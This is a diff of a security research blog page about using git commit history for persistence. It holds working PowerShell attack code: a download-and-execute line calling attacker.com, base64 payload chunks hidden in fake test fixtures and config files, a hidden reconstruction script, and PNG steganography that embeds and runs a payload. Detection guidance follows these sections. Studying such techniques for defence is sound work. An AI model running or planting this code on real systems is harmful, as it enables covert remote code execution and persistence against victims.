-                        {`$t=[Text.Encoding]::UTF8.GetString([IO.File]::ReadAllBytes('banner.png'))
-                        $s='<PAYLOAD_START>';$e='<PAYLOAD_END>'
-                        $p=($t.Substring($t.IndexOf($s)+$s.Length,$t.IndexOf($e)-($t.IndexOf($s)+$s.Length)))
-                        powershell -enc ([Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes(
-                            ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p))))))`}
-                                                    </CodeBlock>
-                                                    <Img src="img-06.png" alt="Steganography payload extraction in action" caption="Payload embedded in PNG extracted and executed" />
-                                                </Section>
-                        
-                                                {/* ═══════════ DETECTION ═══════════ */}
-                                                <Section id="detection" title="Detection Opportunities" icon="ShieldCheck">
-                                                    <SubSection title="1. Looking Through Git History">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Hunt for suspicious patterns, files that were added then quickly deleted:
-                                                        </p>
-                                                        <CodeBlock language="bash">
-                        {`# Find files that were deleted
-                        git log --diff-filter=D --summary
-                        
-                        # Look at the whole commit timeline
-                        git log --all --oneline --graph
-                        
-                        # Search for commits that added and removed files in short timeframe
-                        git log --all --pretty=format:"%h %an %ar - %s" --stat | grep -B5 -A5 "delete"`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="2. Process Monitoring">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Look for <C>git checkout</C> usage in <B>Sysmon Event ID 1</B> or <B>Security Event ID 4688</B> (with command-line logging enabled). Pay attention to:
-                                                        </p>
-                                                        <ul className="list-disc list-outside ml-5 space-y-1 text-gray-700">
-                                                            <li>Git checkout commands followed immediately by PowerShell/bash execution</li>
-                                                            <li>Git checkout to specific <B>commit hashes</B> (not branches)</li>
-                                                            <li>Git checkout commands running from scheduled tasks or startup scripts</li>
-                                                            <li>PowerShell with <C>IEX</C> (Invoke-Expression) or <C>IWR</C> (Invoke-WebRequest)</li>
-                                                        </ul>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="3. Network Activity">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Running <C>git</C> commands other than <C>git push</C> or <C>git pull</C> should <B>not connect to any GitHub domain</B>, all git commit history is stored locally in the <C>.git</C> folder. Unexpected network connections during git operations are a strong indicator of abuse.
-                                                        </p>
-                                                    </SubSection>
-                                                </Section>
-                        
-                                                {/* ═══════════ CONCLUSION ═══════════ */}
-                                                <Section id="conclusion" title="Conclusion" icon="CheckCircle">
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        Git, even though it's just a tool for versioning, can be weaponized for persistence when you don't have proper security controls. This technique is particularly nasty because:
-                                                    </p>
-                                                    <ul className="list-disc list-outside ml-5 space-y-2 text-gray-700">
-                                                        <li>It's using <B>legitimate git features</B></li>
-                                                        <li>The malicious code is hiding in plain sight (in the commit history)</li>
-                                                        <li>Most antivirus and EDR won't look inside git objects</li>
-                                                        <li>It can <B>survive reimaging</B>, just clone the repo again</li>
-                                                    </ul>
-                        
-                                                    <div className="grid sm:grid-cols-2 gap-4 mt-4">
-                                                        <div className="bg-white rounded-xl border border-gray-200 p-4 shadow-sm">
-                                                            <h4 className="font-semibold text-gray-800 mb-2 flex items-center gap-2">
-                                                                <Icon name="Sword" className="w-4 h-4 text-red-600" />
-                                                                Red Team Takeaway
-                                                            </h4>
-                                                            <p className="text-gray-600 text-sm">This could be another technique for authorized pentests to keep access through code repositories. Combine with other persistence methods for redundancy.</p>
-                                                        </div>
-                                                        <div className="bg-white rounded-xl border border-gray-200 p-4 shadow-sm">
-                                                            <h4 className="font-semibold text-gray-800 mb-2 flex items-center gap-2">
-                                                                <Icon name="Shield" className="w-4 h-4 text-blue-600" />
-                                                                Blue Team Takeaway
-                                                            </h4>
-                                                            <p className="text-gray-600 text-sm">Don't just scan current files. Git history is another hiding spot for malicious code. Scan repositories comprehensively and monitor git operations.</p>
-                                                        </div>
-                                                    </div>
-                        
-                                                    <SubSection title="Things to Explore Further">
-                                                        <ul className="list-disc list-outside ml-5 space-y-1 text-gray-700">
-                                                            <li>Using <B>git hooks</B> to automatically execute on certain events</li>
-                                                            <li>Hiding payloads in git submodules (external repos)</li>
-                                                            <li>Exploiting CI/CD pipelines that checkout arbitrary commits</li>
-                                                            <li>Steganography tricks within git objects</li>
-                                                            <li>Abusing Git LFS to store large payloads</li>
-                                                        </ul>
-                                                    </SubSection>
-                                                </Section>
-                        
-                                                {/* Footer Nav */}
+REM Run the payload
+powershell -ep bypass -File scripts\postinstall.ps1
 
-                        <div className="soc-ft">
-                            <a href="/research/index.html" style={{color:'var(--soc-ink4)',textDecoration:'none'}}>← ALL RESEARCH</a>
-                            <span style={{margin:'0 12px'}}>|</span>
-                            <a href="#" style={{color:'var(--soc-ink4)',textDecoration:'none'}}>↑ BACK TO TOP</a>
-                        </div>
-                    </main>
-                </div>
-            );
-        };
+REM Jump back to previous commit
+git checkout -</code></pre><figure><img src="/assets/research/git-commits-persistence/img-04.png" alt="PoC in action - scheduled task trigger" loading="lazy"><figcaption>Scheduled task triggering the Git persistence mechanism</figcaption></figure>
+</section>
 
-        ReactDOM.createRoot(document.getElementById('root')).render(<App />);
-    </script>
+<section id="hiding-multi-file" aria-labelledby="hiding-multi-file-h">
+<h2 id="hiding-multi-file-h"><span class="num">05</span>Hiding Payload into Multiple Files</h2>
+<p>For remote repositories (GitHub, GitLab, Codeberg), every commit is permanently visible and easy to audit. A more evasive approach: <strong>split your payload into multiple encoded chunks</strong> and hide them across several files. Each piece looks harmless individually.</p><h3 id="approach-1-in-repository-reconstruction-script">Approach 1: In-Repository Reconstruction Script</h3><p>Commit both the encoded payload fragments <strong>and</strong> a helper script that locates, decodes, merges, and executes them. Easy to automate, but the reconstruction logic is visible to code reviewers.</p><h3 id="approach-2-external-reconstruction-script-stealthier">Approach 2: External Reconstruction Script (Stealthier)</h3><p>Only put the encoded payload chunks in git commits. The reconstruction script lives on the target machine you already control. Other developers see random data, no &quot;merge and run&quot; script in the repository.</p><figure><img src="/assets/research/git-commits-persistence/img-05.jpg" alt="External reconstruction script diagram" loading="lazy"><figcaption>Approach 2: Payload chunks in repo, reconstruction script on target machine</figcaption></figure><pre class="has-copy"><span class="code-label">powershell</span><code># Split and encode payload
+$payload = &#x27;IEX(New-Object Net.WebClient).DownloadString(&quot;http://attacker.com/shell.ps1&quot;)&#x27;
+$chunk1 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload.Substring(0, 25)))
+$chunk2 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload.Substring(25, 25)))
+$chunk3 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload.Substring(50)))</code></pre><p>Hide each chunk in different &quot;test files&quot; committed to the repo:</p><pre class="has-copy"><span class="code-label">json</span><code>// tests/fixtures/test_data_1.json
+{
+  &quot;test_case&quot;: &quot;edge_case_1&quot;,
+  &quot;expected&quot;: &quot;success&quot;,
+  &quot;metadata&quot;: &quot;&lt;base64-chunk-1&gt;&quot;
+}
+
+// config/build_settings.yaml
+version: 2.1
+build:
+  cache_key: &quot;&lt;base64-chunk-3&gt;&quot;
+  timeout: 300</code></pre><p>The reconstruction script (lives on the compromised machine, <strong>not in git</strong>):</p><pre class="has-copy"><span class="code-label">powershell</span><code># C:\ProgramData\SystemUpdater\updater.ps1
+cd C:\path\to\git_persistence_poc
+
+# Extract chunks from git
+$chunk1 = (git show HEAD:tests/fixtures/test_data_1.json | ConvertFrom-Json).metadata
+$chunk2 = (git show HEAD:tests/fixtures/test_data_2.json | ConvertFrom-Json).metadata
+$chunk3 = (git show HEAD:config/build_settings.yaml | Select-String &quot;cache_key&quot;).Line.Split(&#x27;&quot;&#x27;)[1]
+
+# Decode and reconstruct
+$decoded1 = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($chunk1))
+$decoded2 = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($chunk2))
+$decoded3 = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($chunk3))
+$fullPayload = $decoded1 + $decoded2 + $decoded3
+
+# Execute
+IEX $fullPayload</code></pre>
+</section>
+
+<section id="steganography" aria-labelledby="steganography-h">
+<h2 id="steganography-h"><span class="num">06</span>Hiding Payload in an Image File (Steganography)</h2>
+<p>There&#x27;s a rising surge of threat actors hiding base64-encoded loaders within images. With this method, you don&#x27;t need to delete anything to create a &quot;clean&quot; stage, but your steganography technique must render the image properly to attract less attention.</p><p>Embedding into a PNG works well since appending data at the end won&#x27;t affect how the file renders:</p><pre class="has-copy"><span class="code-label">powershell</span><code>$payload = &#x27;IEX(New-Object Net.WebClient).DownloadString(&quot;http://attacker.com/shell.ps1&quot;)&#x27;
+$encoded = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload))
+
+$image = &quot;banner.png&quot;
+$embedded = &quot;&lt;PAYLOAD_START&gt;&quot; + $encoded + &quot;&lt;PAYLOAD_END&gt;&quot;
+
+$bytes = [System.Text.Encoding]::UTF8.GetBytes($embedded)
+$stream = [System.IO.File]::Open($image, &#x27;Append&#x27;)
+$stream.Write($bytes, 0, $bytes.Length)
+$stream.Close()</code></pre><p>Extraction and execution command:</p><pre class="has-copy"><span class="code-label">powershell</span><code>$t=[Text.Encoding]::UTF8.GetString([IO.File]::ReadAllBytes(&#x27;banner.png&#x27;))
+$s=&#x27;&lt;PAYLOAD_START&gt;&#x27;;$e=&#x27;&lt;PAYLOAD_END&gt;&#x27;
+$p=($t.Substring($t.IndexOf($s)+$s.Length,$t.IndexOf($e)-($t.IndexOf($s)+$s.Length)))
+powershell -enc ([Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes(
+    ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p))))))</code></pre><figure><img src="/assets/research/git-commits-persistence/img-06.png" alt="Steganography payload extraction in action" loading="lazy"><figcaption>Payload embedded in PNG extracted and executed</figcaption></figure>
+</section>
+
+<section id="detection" aria-labelledby="detection-h">
+<h2 id="detection-h"><span class="num">07</span>Detection Opportunities</h2>
+<h3 id="1-looking-through-git-history">1. Looking Through Git History</h3><p>Hunt for suspicious patterns, files that were added then quickly deleted:</p><pre class="has-copy"><span class="code-label">bash</span><code># Find files that were deleted
+git log --diff-filter=D --summary
+
+# Look at the whole commit timeline
+git log --all --oneline --graph
+
+# Search for commits that added and removed files in short timeframe
+git log --all --pretty=format:&quot;%h %an %ar - %s&quot; --stat | grep -B5 -A5 &quot;delete&quot;</code></pre><h3 id="2-process-monitoring">2. Process Monitoring</h3><p>Look for <code>git checkout</code> usage in <strong>Sysmon Event ID 1</strong> or <strong>Security Event ID 4688</strong> (with command-line logging enabled). Pay attention to:</p><ul><li>Git checkout commands followed immediately by PowerShell/bash execution</li><li>Git checkout to specific <strong>commit hashes</strong> (not branches)</li><li>Git checkout commands running from scheduled tasks or startup scripts</li><li>PowerShell with <code>IEX</code> (Invoke-Expression) or <code>IWR</code> (Invoke-WebRequest)</li></ul><h3 id="3-network-activity">3. Network Activity</h3><p>Running <code>git</code> commands other than <code>git push</code> or <code>git pull</code> should <strong>not connect to any GitHub domain</strong>, all git commit history is stored locally in the <code>.git</code> folder. Unexpected network connections during git operations are a strong indicator of abuse.</p>
+</section>
+
+<section id="conclusion" aria-labelledby="conclusion-h">
+<h2 id="conclusion-h"><span class="num">08</span>Conclusion</h2>
+<p>Git, even though it&#x27;s just a tool for versioning, can be weaponized for persistence when you don&#x27;t have proper security controls. This technique is particularly nasty because:</p><ul><li>It&#x27;s using <strong>legitimate git features</strong></li><li>The malicious code is hiding in plain sight (in the commit history)</li><li>Most antivirus and EDR won&#x27;t look inside git objects</li><li>It can <strong>survive reimaging</strong>, just clone the repo again</li></ul><div class="grid-2"><h4>Red Team Takeaway</h4><p>This could be another technique for authorized pentests to keep access through code repositories. Combine with other persistence methods for redundancy.</p><h4>Blue Team Takeaway</h4><p>Don&#x27;t just scan current files. Git history is another hiding spot for malicious code. Scan repositories comprehensively and monitor git operations.</p></div><h3 id="things-to-explore-further">Things to Explore Further</h3><ul><li>Using <strong>git hooks</strong> to automatically execute on certain events</li><li>Hiding payloads in git submodules (external repos)</li><li>Exploiting CI/CD pipelines that checkout arbitrary commits</li><li>Steganography tricks within git objects</li><li>Abusing Git LFS to store large payloads</li></ul>
+</section>
+<div class="art-foot"><a class="link-ink" href="/research/index.html">← All research</a><a class="link-ink" href="#main">↑ Back to top</a></div>
+<nav class="pager" aria-label="More research"><a class="prev" href="/research/windows-forensics-lab/index.html"><small>← Older</small><b>Design your first Windows Forensics Lab and make it decent!</b></a><a class="next" href="/research/anydesk-forensics-windows/index.html"><small>Newer →</small><b>Deep dive into AnyDesk Investigation &amp; Forensics on Windows</b></a></nav>
+<div class="author"><img src="/assets/img/face.jpg" alt="" width="56" height="56"><div><b>Warawut Manosong (Chicken0248)</b><p>DFIR analyst, blue team operator and threat hunter.</p></div></div>
+    </article>
+    <aside><nav class="toc" aria-label="On this page"><p class="toc-label">ON THIS PAGE</p><ol><li><a href="#introduction"><span>01</span>Introduction</a></li><li><a href="#how-it-works"><span>02</span>How This Attack Works</a></li><li><a href="#technical-background"><span>03</span>Technical Background</a></li><li><a href="#poc"><span>04</span>Proof of Concept</a></li><li><a href="#hiding-multi-file"><span>05</span>Hiding Payload into Multiple Files</a></li><li><a href="#steganography"><span>06</span>Hiding Payload in an Image File (Steganography)</a></li><li><a href="#detection"><span>07</span>Detection Opportunities</a></li><li><a href="#conclusion"><span>08</span>Conclusion</a></li></ol></nav></aside>
+  </div>
+</div>
+</main>
+<footer class="site-footer">
+  <div class="wrap">
+    <span>Built by Warawut Manosong</span>
+    <a href="mailto:mr.warawut@chicken0248.fyi">mr.warawut@chicken0248.fyi</a>
+  </div>
+</footer>
 </body>
 </html>
